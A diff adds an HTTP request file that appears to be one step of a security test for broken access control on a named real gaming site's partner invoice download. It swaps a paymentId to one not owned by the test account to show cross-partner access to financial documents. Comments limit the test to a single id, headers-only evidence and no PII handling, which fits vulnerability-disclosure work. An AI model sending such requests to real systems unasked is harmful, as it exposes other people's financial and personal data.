@@ -1,0 +1,13 @@
+# RUNG 3 — cross-partner impact: ONE foreign id, redact, STOP. Fire ONLY if rung 1/2 confirmed object check absent
+# AND operator wants cross-tenant severity demonstrated.
+# Identity: B = ladnnin, uid 29394237. Single variable vs baseline: paymentId 32900 -> 32901 (adjacent, NOT owned by B).
+GET /en/partnership/?process=downloadPartnerInvoice&paymentId=32901&v=1797400000003 HTTP/2
+Host: www.instant-gaming.com
+Cookie: {{B_COOKIE}}
+Accept: application/pdf,*/*
+Referer: https://www.instant-gaming.com/en/partnership/
+
+# ORACLE: 200 + application/pdf for 32901 (id absent from B's partnerPayments) => cross-partner financial-document read.
+# HARD FLOOR GUARD: fire EXACTLY ONE foreign id. On first foreign 200, STOP. Record header-only redacted existence
+#   proof (status, content-type, content-length, "id not B's"). Do NOT open/parse/store/transmit the PII. NO range walk,
+#   NO second id, NO enumeration. If 404/403, do NOT probe other ids — log and stop; rung-1 proof already stands.
